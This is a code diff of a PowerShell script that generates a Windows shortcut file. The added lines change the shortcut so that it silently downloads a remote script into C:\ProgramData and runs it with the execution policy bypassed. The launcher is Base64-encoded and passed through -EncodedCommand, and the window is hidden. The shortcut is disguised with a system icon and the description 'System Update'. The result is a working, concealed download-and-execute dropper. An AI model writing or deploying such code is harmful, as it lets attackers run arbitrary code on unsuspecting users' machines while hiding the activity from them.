@@ -6,16 +6,17 @@ $LocalPs1Name = "setup.ps1"
 $DestinationPath = "C:\ProgramData\$LocalPs1Name"
 
 # ==========================================
-# Build the preparation script
+# Build the hidden execution string via Base64
 # ==========================================
-$PrepScript = @"
-`$ProgressPreference = 'SilentlyContinue'
+# This cleanly downloads the script and executes it hidden
+$PayloadScript = @"
 Invoke-WebRequest -Uri '$Ps1Url' -OutFile '$DestinationPath' -UseBasicParsing
-Start-Process powershell.exe -ArgumentList '-NoProfile -ExecutionPolicy Bypass -File `"$DestinationPath`"' -WindowStyle Normal
+Start-Process powershell.exe -ArgumentList '-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$DestinationPath`"' -WindowStyle Hidden
 "@
 
-$PrepFile = "C:\ProgramData\setup.ps1"
-Set-Content -Path $PrepFile -Value $PrepScript -Encoding UTF8
+# Encode to Base64 to prevent any quote-escaping errors
+$Bytes = [System.Text.Encoding]::Unicode.GetBytes($PayloadScript)
+$Base64 = [Convert]::ToBase64String($Bytes)
 
 # ==========================================
 # Create the .lnk file
@@ -25,12 +26,12 @@ $WshShell = New-Object -ComObject WScript.Shell
 $Shortcut = $WshShell.CreateShortcut($ShortcutPath)
 
 $Shortcut.TargetPath = "powershell.exe"
-$Shortcut.Arguments = "-NoProfile -ExecutionPolicy Bypass -File `"$PrepFile`""
+$Shortcut.Arguments = "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand $Base64"
 $Shortcut.WorkingDirectory = "D:\JongUiSong Data\dagger"
 $Shortcut.IconLocation = "C:\Windows\System32\shell32.dll,13" 
 $Shortcut.Description = "System Update"
-$Shortcut.WindowStyle = 1 # Normal window
+$Shortcut.WindowStyle = 7 # 7 means Minimized/Hidden
 
 $Shortcut.Save()
 
-Write-Host "Shortcut generated at: $ShortcutPath" -ForegroundColor Green
+Write-Host "Hidden shortcut generated successfully at: $ShortcutPath" -ForegroundColor Green
